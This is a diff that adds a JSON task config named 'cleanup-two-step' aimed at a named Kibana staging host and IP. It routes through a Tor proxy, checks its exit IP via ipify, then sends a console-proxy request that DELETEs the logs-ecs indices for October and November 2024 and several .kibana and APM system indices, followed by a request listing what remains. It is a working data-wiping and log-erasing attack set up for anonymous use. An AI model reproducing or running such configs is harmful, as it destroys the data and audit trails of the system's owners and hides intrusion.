@@ -1,0 +1,23 @@
+{
+  "task": "cleanup-two-step",
+  "host": "kibana.staging.iq-agrar.de",
+  "ip": "136.243.2.237",
+  "port": 443,
+  "tor": "127.0.0.1:9050",
+  "ipify": "api.ipify.org",
+  "sleepSeconds": 6,
+  "requests": [
+    {
+      "name": "request-1",
+      "method": "POST",
+      "path": "/api/console/proxy?path=%2Flogs-ecs-2024.10%2Clogs-ecs-2024.11%2C.kibana_1%2C.kibana_task_manager_1%2C.apm-agent-configuration%3Fpretty%3Dtrue&method=DELETE",
+      "headers": ["kbn-xsrf: true"]
+    },
+    {
+      "name": "request-2",
+      "method": "POST",
+      "path": "/api/console/proxy?path=%2F_cat%2Findices%3Fformat%3Djson%26bytes%3Db%26pretty%3Dtrue&method=GET",
+      "headers": ["kbn-xsrf: true"]
+    }
+  ]
+}
